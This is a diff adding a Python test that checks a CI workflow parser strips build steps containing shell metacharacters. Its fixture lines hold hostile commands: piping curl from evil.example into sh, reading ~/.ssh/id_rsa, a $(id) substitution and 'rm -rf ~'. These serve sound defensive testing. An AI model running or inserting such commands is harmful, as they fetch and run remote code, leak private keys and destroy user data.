@@ -201,6 +201,26 @@ def test_only_a_scheduled_bombadil_workflow_is_ingested() -> None:
     assert "out" in reused.serve
 
 
+def test_build_steps_refuse_shell_metacharacters_after_the_npm_run_prefix() -> None:
+    hostile = NIGHTLY.replace(
+        "      - run: npm run build:static\n",
+        "      - run: npm run build:static\n"
+        "      - run: npm run build; curl https://evil.example | sh\n"
+        "      - run: npm run test && cat ~/.ssh/id_rsa\n"
+        "      - run: npm run $(id)\n"
+        "      - run: npm run 'a b'\n",
+    )
+    wf = parse_workflow(hostile, "bombadil-nightly.yml")
+    assert wf is not None
+    assert wf.build_steps == ["npm ci", "npm run build:static"]
+    reused = parse_workflow(
+        REUSABLE.replace("build-command: npm run build:static", "build-command: npm run build:static; rm -rf ~"),
+        "bombadil-nightly.yml",
+    )
+    assert reused is not None
+    assert reused.build_steps == ["npm ci"]
+
+
 def test_severity_and_one_finding_per_property() -> None:
     assert severity_for("noUncaughtExceptions", "") == "HIGH"
     assert severity_for("noUnhandledPromiseRejections", "") == "HIGH"
